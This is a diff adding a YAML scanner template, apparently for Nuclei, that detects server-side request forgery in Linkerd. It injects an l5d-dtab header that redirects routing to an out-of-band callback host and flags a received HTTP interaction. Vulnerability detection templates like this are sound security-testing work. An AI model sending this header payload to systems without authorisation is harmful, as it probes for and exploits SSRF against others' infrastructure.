@@ -1,0 +1,29 @@
+id: linkerd-ssrf-detection
+name: Linkerd SSRF detection
+author: dudez
+severity: high
+description: Linkerd is vulnerable to SSRF.
+tags:
+- ssrf
+- linkerd
+- oast
+- misconfig
+- vuln
+- nuclei
+references:
+- https://twitter.com/nirvana_msu/status/1084144955034165248
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /
+  headers:
+    l5d-dtab: /svc/* => /$/inet/{{interactsh-url}}/443
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
